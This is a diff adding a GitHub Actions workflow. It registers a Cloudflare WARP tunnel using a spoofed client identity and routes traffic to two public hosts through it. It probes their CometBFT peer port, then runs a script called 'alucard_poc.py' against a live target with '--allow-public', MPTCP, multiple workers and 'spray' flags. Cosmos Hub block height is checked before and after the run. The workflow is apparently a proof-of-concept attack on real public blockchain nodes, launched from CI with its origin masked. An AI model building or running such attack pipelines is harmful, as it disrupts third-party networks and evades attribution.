@@ -1,0 +1,70 @@
+name: warp4
+on:
+  push:
+    paths:
+      - '.github/workflows/warp4.yml'
+  workflow_dispatch:
+
+jobs:
+  warp4:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 16
+    steps:
+      - uses: actions/checkout@v4
+      - name: install
+        run: sudo apt-get update -qq && sudo apt-get install -y -qq wireguard-tools curl jq
+      - name: warp-up
+        run: |
+          set -e
+          wg genkey > /tmp/wpriv; wg pubkey < /tmp/wpriv > /tmp/wpub
+          TOS=$(date -u +%Y-%m-%dT%H:%M:%S.000Z)
+          jq -n --arg k "$(cat /tmp/wpub)" --arg t "$TOS" '{fcm_token:"",install_id:"",key:$k,locale:"en_US",model:"PC",tos:$t,serial_number:"",os_version:"16.0.0",key_type:"curve25519",tunnel_type:"wireguard"}' > /tmp/body.json
+          curl -s -m 30 -X POST "https://api.cloudflareclient.com/v0a5641/reg" -H "Content-Type: application/json" -H "User-Agent: 1.1.1.1/6.38.9-5641 (Android 16.0.0)" -H "CF-Client-Version: a-6.38.9-5641" --data @/tmp/body.json -o /tmp/resp.json
+          PEER=$(jq -r '.config.peers[0].public_key' /tmp/resp.json)
+          ADDR=$(jq -r '.config.interface.addresses.v4' /tmp/resp.json)
+          ENDPOINT=$(jq -r '.config.peers[0].endpoint.v4' /tmp/resp.json | sed 's/:0$/:2408/')
+          echo "REG id=$(jq -r .id /tmp/resp.json) type=$(jq -r .account.account_type /tmp/resp.json) ADDR=$ADDR ENDPOINT=$ENDPOINT"
+          printf '[Interface]\nPrivateKey = %s\n[Peer]\nPublicKey = %s\nAllowedIPs = 0.0.0.0/0\nEndpoint = %s\n' "$(cat /tmp/wpriv)" "$PEER" "$ENDPOINT" > /tmp/warp0.conf
+          sudo ip link add warp0 type wireguard
+          sudo wg setconf warp0 /tmp/warp0.conf
+          sudo ip addr add "$ADDR/32" dev warp0
+          sudo ip link set up dev warp0
+          for ip in 1.1.1.1 78.46.79.242 64.23.136.132; do sudo ip route replace $ip/32 dev warp0; done
+          sleep 2
+      - name: rpc-before
+        run: |
+          echo "RPC-BEFORE $(date -u +%FT%TZ)"
+          curl -s -m 15 https://cosmos-rpc.polkachu.com/status | jq -c '{net:.result.node_info.network, ver:.result.node_info.version, height:.result.sync_info.latest_block_height, ts:.result.sync_info.latest_block_time}' || true
+      - name: accept
+        run: |
+          sudo python3 scripts/accept.py | tee accept.log || true
+      - name: probe
+        run: |
+          TGT=""
+          for i in 1 2 3; do
+            sudo python3 scripts/probe_matrix.py 78.46.79.242:26656 64.23.136.132:26656 | tee matrix.log
+            TGT=$(grep "echo=YES" matrix.log | head -1 | awk '{print $2}')
+            if [ -n "$TGT" ]; then break; fi
+            sleep 2
+          done
+          echo "${TGT:-}" > /tmp/race_target
+          echo "RACE_TARGET=$TGT"
+      - name: race-mptcp
+        run: |
+          if [ -s /tmp/race_target ]; then
+            echo "RACE $(date -u +%FT%TZ) target=$(cat /tmp/race_target) flags=--mptcp"
+            sudo PYTHONUNBUFFERED=1 timeout 300 python3 alucard_poc.py $(cat /tmp/race_target) --allow-public --mptcp --duration 180 --workers 6 --spray 1 --spray-rate 1 2>&1 | tee race.log
+          else
+            echo "no echo target; skip race" | tee race.log
+          fi
+      - name: rpc-after
+        if: always()
+        run: |
+          echo "RPC-AFTER $(date -u +%FT%TZ)"
+          curl -s -m 15 https://cosmos-rpc.polkachu.com/status | jq -c '{net:.result.node_info.network, ver:.result.node_info.version, height:.result.sync_info.latest_block_height, ts:.result.sync_info.latest_block_time}' || true
+      - name: summary
+        if: always()
+        run: |
+          echo "=== accept.log"; cat accept.log 2>/dev/null || true
+          echo "=== matrix.log"; cat matrix.log 2>/dev/null || true
+          echo "=== race.log head/tail"; head -12 race.log 2>/dev/null || true; tail -30 race.log 2>/dev/null || true
